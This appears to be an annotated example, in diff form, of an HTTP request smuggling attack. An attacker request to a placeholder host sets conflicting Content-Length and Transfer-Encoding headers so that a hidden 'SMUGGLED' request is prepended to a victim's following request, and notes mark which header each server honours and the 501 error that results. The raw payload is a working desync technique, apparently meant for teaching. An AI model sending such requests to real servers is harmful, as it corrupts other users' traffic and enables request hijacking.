@@ -1,0 +1,17 @@
+{[!!!attacker!!!]POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 4[!!!hidden - overridden by TE!!!]
+Transfer-Encoding: chunked[!!!visible - supported - overrides CL!!!]
+
+25
+SMUGGLED / HTTP/1.1
+Host: blah
+Content-Length: 10
+
+x=
+0
+
+}[!!!recv response 1 here!!!]{[!!!victim!!!]GET / HTTP/1.1
+Host: blah
+
+}[!!!recv response 2 here - 501 error!!!]{
